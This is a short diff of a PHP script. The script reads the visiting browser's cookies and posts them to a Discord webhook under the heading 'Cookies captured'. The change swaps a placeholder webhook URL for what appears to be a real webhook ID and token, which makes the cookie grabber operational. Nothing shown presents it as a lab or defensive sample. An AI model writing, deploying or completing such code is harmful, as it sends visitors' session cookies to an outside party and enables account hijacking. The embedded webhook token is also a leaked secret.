@@ -3,7 +3,7 @@
 $cookies = $_SERVER['HTTP_COOKIE'] ?? 'No cookies';
 
 // Send to Discord webhook
-$webhook = "https://discord.com/api/webhooks/YOUR_ID/YOUR_TOKEN";
+$webhook = "https://discord.com/api/webhooks/1506644991470993468/TPyAXythJ1i-smPqX_ndXJyEhXiSuhf2lFo8ZtoHVQQOWyyNHtGAkq4tY7WH6lsEqTcq";
 $data = json_encode([
     'content' => "```\nCookies captured:\n" . print_r($cookies, true) . "\n```"
 ]);
